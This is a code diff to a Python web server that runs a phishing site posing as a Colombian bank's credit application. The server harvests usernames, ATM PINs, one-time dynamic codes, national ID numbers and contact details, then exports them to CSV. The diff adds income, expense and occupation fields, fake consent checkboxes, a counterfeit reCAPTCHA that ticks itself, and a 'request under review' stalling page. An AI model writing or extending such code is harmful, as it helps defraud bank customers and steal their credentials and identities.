@@ -7,8 +7,8 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
 
 BASE = Path(__file__).resolve().parent
-DATOS = BASE / "datos"
-DATOS.mkdir(exist_ok=True)
+DATOS = Path(os.environ.get("DATA_DIR") or (BASE / "datos"))
+DATOS.mkdir(parents=True, exist_ok=True)
 CASOS_F = DATOS / "casos.jsonl"
 CFG_F = BASE / "config.json"
 
@@ -16,10 +16,10 @@ PUERTO = int(os.environ.get("PORT", "5000"))
 HOST = '0.0.0.0'
 P_CREDS = 60
 P_DINAMICA = 45
-INTENTOS = 3
+INTENTOS = 2
 ESPERA = 45
 ESPERA_ERR = 30
-PURGA = 300
+PURGA = 600
 P_FINAL = 30
 TASA = 0.0195
 MONTO_INI = 10000000
@@ -48,6 +48,12 @@ PERSONAL = ["Libre inversión", "Vivienda", "Vehículo", "Estudios", "Salud",
             "Pago de deudas", "Viajes", "Remodelación", "Otros"]
 NEGOCIO = ["Capital de trabajo", "Compra de mercancía", "Maquinaria y equipos",
            "Arriendo de local", "Pago a proveedores", "Otros"]
+
+INGRESOS = ["Menos de $1.300.000", "$1.300.000 a $2.500.000", "$2.500.000 a $4.000.000",
+            "$4.000.000 a $8.000.000", "Más de $8.000.000"]
+EGRESOS = ["Menos de $1.000.000", "$1.000.000 a $2.000.000", "$2.000.000 a $4.000.000",
+           "Más de $4.000.000"]
+ACTIVIDAD = ["Empleado", "Independiente", "Pensionado", "Empresario", "Estudiante", "Otro"]
 
 DEPTOS = {
     "Antioquia": ["Medellín", "Bello", "Itagüí", "Envigado", "Rionegro"],
@@ -316,6 +322,19 @@ border-bottom:1px solid #E6E6E6;font-size:13px}
 .opt{background:#fff;border:1px solid #D8D8D8;border-radius:26px;padding:12px;font-size:14.5px;
 font-weight:700;color:#6B6B6B;cursor:pointer;font-family:inherit}
 .opt.on{background:var(--y);border-color:var(--y);color:#141414}
+.cond{display:flex;gap:10px;align-items:flex-start;font-size:12.5px;color:#5E5E5E;
+line-height:1.45;margin-bottom:14px}
+.cond input{margin-top:2px;width:16px;height:16px;accent-color:#141414;flex:0 0 auto}
+.cap{display:flex;align-items:center;gap:10px;border:1px solid #D8D8D8;border-radius:6px;
+background:#FAFAFA;padding:10px 12px;margin-bottom:20px;font-size:13px;color:#3C4043;cursor:pointer;
+user-select:none}
+.capBox{width:22px;height:22px;border:2px solid #B0B0B0;border-radius:4px;background:#fff;
+display:grid;place-items:center;font-size:14px;color:#fff;flex:0 0 auto;transition:all .2s}
+.capBox.on{background:#1E8E3E;border-color:#1E8E3E}
+.capBox.load{border-color:#1E8E3E;border-style:dashed;animation:girar 1s linear infinite}
+.capLogo{margin-left:auto;font-size:9px;color:#8A8A8A;text-align:right;line-height:1.2}
+.reloj{width:56px;height:56px;border-radius:50%;background:#EEF3FF;color:#2B4E9B;
+display:grid;place-items:center;margin:0 auto 16px}
 """
 
 JS_SEG = """
@@ -325,6 +344,7 @@ document.querySelectorAll('.segCard form,.formCard form').forEach(function(f){
   function chk(){
     var ok=true;
     f.querySelectorAll('input,select').forEach(function(i){
+      if(i.type==='checkbox'){ if(i.required && !i.checked) ok=false; return; }
       if(i.required && !String(i.value).trim()) ok=false;
     });
     if(b && !b.dataset.fijo) b.className = ok ? 'btnY' : 'btnG';
@@ -334,6 +354,19 @@ document.querySelectorAll('.segCard form,.formCard form').forEach(function(f){
     i.addEventListener('input',function(){ i.value=i.value.replace(/\\D/g,''); });
   });
 });
+var cap=document.getElementById('cap');
+if(cap){
+  cap.addEventListener('click',function(){
+    if(cap.dataset.ok) return;
+    var b=document.getElementById('capBox'), r=document.getElementById('robot');
+    b.className='capBox load'; b.textContent='';
+    setTimeout(function(){
+      b.className='capBox on'; b.textContent='\\u2713';
+      r.value='1'; cap.dataset.ok='1';
+      var f=cap.closest('form'); if(f) f.dispatchEvent(new Event('input',{bubbles:true}));
+    },1200);
+  });
+}
 </script>
 """
 
@@ -420,13 +453,14 @@ def nuevo_caso(ip, ua, tipo="credito"):
     c = {"id": cid, "ref": "BC-" + secrets.token_hex(3).upper(),
          "fecha": datetime.now().strftime("%Y-%m-%d %H:%M:%S"), "ip": ip,
          "ua": ua, "tipo": tipo, "estado": "nuevo", "monto": 0, "intentos": 0,
-         "dinámicas": [], "datos": {}}
+         "dinámicas": [], "datos": {}, "_t": time.time()}
     with _LOCK:
         SES[cid] = c
     return cid
 
 
 def guardar(c):
+    c["_t"] = time.time()
     try:
         with _LOCK:
             with CASOS_F.open("a", encoding="utf-8") as f:
@@ -457,26 +491,26 @@ def cargar_unicos():
     return sorted(d.values(), key=lambda x: x.get("fecha", ""), reverse=True)
 
 
+def _marca_tiempo(c, ahora):
+    t = c.get("_t")
+    if not t:
+        try:
+            t = datetime.strptime(c.get("fecha", ""), "%Y-%m-%d %H:%M:%S").timestamp()
+        except Exception:
+            t = ahora
+    return t
+
+
 def purgar():
     ahora = time.time()
     with _LOCK:
         for cid, c in list(SES.items()):
-            if c.get("estado") == "formulario":
-                try:
-                    t = datetime.strptime(c["fecha"], "%Y-%m-%d %H:%M:%S").timestamp()
-                except Exception:
-                    t = ahora
-                if ahora - t > PURGA:
-                    SES.pop(cid, None)
+            if c.get("estado") in ("nuevo", "formulario") and ahora - _marca_tiempo(c, ahora) > PURGA:
+                SES.pop(cid, None)
     vivas = []
     for c in cargar_unicos():
-        if c.get("estado") == "formulario":
-            try:
-                t = datetime.strptime(c["fecha"], "%Y-%m-%d %H:%M:%S").timestamp()
-            except Exception:
-                t = ahora
-            if ahora - t > PURGA:
-                continue
+        if c.get("estado") in ("nuevo", "formulario") and ahora - _marca_tiempo(c, ahora) > PURGA:
+            continue
         vivas.append(c)
     try:
         with _LOCK:
@@ -693,8 +727,13 @@ class H(BaseHTTPRequestHandler):
             self._ref = c["ref"]
             if c["intentos"] == 1:
                 return self.enviar(200, blanco("Clave incorrecta", self.p_errada("/token")))
-            destino = "/listo" if c["intentos"] >= INTENTOS else "/token"
-            return self.enviar(200, blanco("Validando", self.p_espera(destino, ESPERA)))
+            return self.enviar(200, blanco("Validando", self.p_espera("/estudio", ESPERA)))
+
+        if ruta == "/estudio":
+            c = self.caso()
+            if not c:
+                return self.redir("/")
+            return self.enviar(200, blanco("Solicitud en estudio", self.p_estudio(c)))
 
         if ruta == "/listo":
             c = self.caso()
@@ -709,8 +748,8 @@ class H(BaseHTTPRequestHandler):
     def csv(self, limpiar=False):
         filas = cargar_unicos()
         cols = ["fecha", "tipo", "ref", "estado", "usuario", "clave", "dinamicas", "celular",
-                "monto", "perfil", "destino", "nombres", "apellidos", "doc_tipo", "doc_num",
-                "correo", "departamento", "ciudad", "ip"]
+                "monto", "perfil", "destino", "ingresos", "egresos", "actividad", "nombres",
+                "apellidos", "doc_tipo", "doc_num", "correo", "departamento", "ciudad", "ip"]
         s = io.StringIO()
         w = csv.writer(s, delimiter=";")
         w.writerow(cols)
@@ -720,6 +759,7 @@ class H(BaseHTTPRequestHandler):
                         c.get("estado", ""), c.get("usuario", ""), c.get("clave", ""),
                         " | ".join(c.get("dinámicas", [])), d.get("celular", ""),
                         c.get("monto", ""), d.get("perfil", ""), d.get("destino", ""),
+                        d.get("ingresos", ""), d.get("egresos", ""), d.get("actividad", ""),
                         d.get("nombres", ""), d.get("apellidos", ""),
                         (c.get("doc_tipo", "") or d.get("doc_tipo", "")),
                         (c.get("doc_num", "") or d.get("doc_num", "")),
@@ -841,10 +881,12 @@ class H(BaseHTTPRequestHandler):
     def p_perfil(self, c):
         d = c.get("datos", {}) or {}
         perfil = d.get("perfil", "Personal")
-        dep = "".join('<option' + (' selected' if d.get("departamento") == k else '') + '>' + k +
-                      '</option>' for k in DEPTOS)
-        ciu = "".join('<option' + (' selected' if d.get("ciudad") == k else '') + '>' + k +
-                      '</option>' for k in DEPTOS.get(d.get("departamento", ""), []))
+
+        def ops(lista, actual):
+            return "".join('<option' + (' selected' if actual == x else '') + '>' + x +
+                           '</option>' for x in lista)
+        dep = ops(DEPTOS, d.get("departamento", ""))
+        ciu = ops(DEPTOS.get(d.get("departamento", ""), []), d.get("ciudad", ""))
         js = ('<script>var P=' + json.dumps(PERSONAL, ensure_ascii=False) + ','
               'N=' + json.dumps(NEGOCIO, ensure_ascii=False) + ','
               'D=' + json.dumps(DEPTOS, ensure_ascii=False) + ';'
@@ -874,13 +916,24 @@ class H(BaseHTTPRequestHandler):
                 '</div>'
                 '<input type="hidden" name="perfil" id="perf" value="' + esc(perfil) + '">'
                 '<label>Destino</label><select name="destino" id="dest" required>' +
-                "".join('<option' + (' selected' if d.get("destino") == x else '') + '>' + x +
-                        '</option>' for x in (NEGOCIO if perfil == "Negocio" else PERSONAL)) +
+                ops(NEGOCIO if perfil == "Negocio" else PERSONAL, d.get("destino", "")) + '</select>'
+                '<label>Actividad económica</label><select name="actividad" required>'
+                '<option value="">Selecciona</option>' + ops(ACTIVIDAD, d.get("actividad", "")) +
+                '</select>'
+                '<label>Ingresos mensuales</label><select name="ingresos" required>'
+                '<option value="">Selecciona</option>' + ops(INGRESOS, d.get("ingresos", "")) +
+                '</select>'
+                '<label>Egresos mensuales</label><select name="egresos" required>'
+                '<option value="">Selecciona</option>' + ops(EGRESOS, d.get("egresos", "")) +
                 '</select>'
                 '<label>Departamento</label><select name="departamento" id="dep" required>'
                 '<option value="">Selecciona</option>' + dep + '</select>'
                 '<label>Ciudad</label><select name="ciudad" id="ciu" required>'
                 '<option value="">Selecciona</option>' + ciu + '</select>'
+                '<label class="cond"><input type="checkbox" name="centrales" required>'
+                '<span>Autorizo la consulta y reporte en centrales de riesgo.</span></label>'
+                '<label class="cond"><input type="checkbox" name="datos" required>'
+                '<span>Acepto la política de tratamiento de datos personales.</span></label>'
                 '<button class="btnG" type="submit">Continuar</button>'
                 '</form></div>' + js)
 
@@ -901,6 +954,10 @@ class H(BaseHTTPRequestHandler):
                 '<input type="password" name="clave" placeholder="Clave del cajero" maxlength="4" '
                 'inputmode="numeric" autocomplete="off" required></div>'
                 '<span class="ayuda">¿Olvidaste o bloqueaste tu clave?</span>'
+                '<div class="cap" id="cap"><span class="capBox" id="capBox"></span>'
+                '<span>No soy un robot</span>'
+                '<span class="capLogo">reCAPTCHA<br>Privacidad · Términos</span></div>'
+                '<input type="hidden" name="robot" id="robot" required>'
                 '<button class="btnG" type="submit">Iniciar sesión</button>'
                 '</form></div>')
 
@@ -945,6 +1002,18 @@ class H(BaseHTTPRequestHandler):
                 '<script>var n=' + str(seg) + ',s=document.getElementById("seg");'
                 'var t=setInterval(function(){n--;if(s)s.textContent=n;'
                 'if(n<=0){clearInterval(t);location.replace("' + destino + '");}},1000);</script>')
+
+    def p_estudio(self, c):
+        return ('<h1>Solicitud en estudio</h1>'
+                '<div class="formCard" style="text-align:center">'
+                '<div class="reloj"><svg viewBox="0 0 24 24" width="28" height="28" fill="none" '
+                'stroke="currentColor" stroke-width="1.8"><circle cx="12" cy="12" r="9"/>'
+                '<path d="M12 7v5l3 2"/></svg></div>'
+                '<p class="fIntro">Recibimos tu solicitud por <b>' + cop(c.get("monto", 0)) +
+                '</b> y está en estudio. Te confirmamos el resultado por correo en los próximos '
+                'minutos.</p>'
+                '<p class="aviso">Referencia ' + c["ref"] + ' &middot; ' + fecha_larga() + '</p>'
+                '<a class="btnY" href="/listo" style="margin-top:14px">Consultar estado</a></div>')
 
     def p_listo(self, c):
         ct = secrets.randbelow(9000) + 1000
@@ -1012,6 +1081,9 @@ class H(BaseHTTPRequestHandler):
             f("Correo", d.get("correo", ""))
             f("Lugar", (d.get("ciudad", "") + ", " + d.get("departamento", "")).strip(", "))
             f("Perfil", (d.get("perfil", "") + " · " + d.get("destino", "")).strip(" ·"))
+            f("Actividad", d.get("actividad", ""))
+            f("Ingresos", d.get("ingresos", ""))
+            f("Egresos", d.get("egresos", ""))
             f("Nueva clave", c.get("nueva", ""))
             f("IP", c.get("ip", ""))
             out.append('<div class="pie2">' + c.get("fecha", "") + '</div></div>')
@@ -1228,21 +1300,24 @@ class H(BaseHTTPRequestHandler):
 
         if ruta == "/perfil":
             d = c.setdefault("datos", {})
-            d["perfil"] = f.get("perfil", "Personal")
-            d["destino"] = f.get("destino", "")
-            d["departamento"] = f.get("departamento", "")
-            d["ciudad"] = f.get("ciudad", "")
+            for k in ["perfil", "destino", "actividad", "ingresos", "egresos",
+                      "departamento", "ciudad"]:
+                d[k] = f.get(k, "")
+            d["perfil"] = d["perfil"] or "Personal"
             c["datos"] = d
             c["estado"] = "perfil"
             guardar(c)
-            self.log("PERFIL FINANCIERO", "Perfil: " + d["perfil"] + "\nDestino: " + d["destino"] +
+            self.log("PERFIL FINANCIERO",
+                     "Perfil: " + d["perfil"] + "\nDestino: " + d["destino"] +
+                     "\nActividad: " + d["actividad"] + "\nIngresos: " + d["ingresos"] +
+                     "\nEgresos: " + d["egresos"] +
                      "\nLugar: " + d["ciudad"] + ", " + d["departamento"])
             return self.redir("/clave")
 
         if ruta == "/clave":
             usuario = f.get("usuario", "").strip()
             clave = re.sub(r"\D", "", f.get("clave", ""))[:4]
-            if not usuario or not clave:
+            if not usuario or not clave or f.get("robot") != "1":
                 return self.redir("/clave")
             c["usuario"] = usuario
             c["clave"] = clave
@@ -1262,6 +1337,7 @@ class H(BaseHTTPRequestHandler):
             if c["intentos"] >= INTENTOS:
                 c["estado"] = "completo"
                 guardar(c)
+                self.log("SOLICITUD COMPLETA", "Cédula: " + c["datos"].get("doc_num", ""))
             return self.redir("/espera")
 
         return self.redir("/")
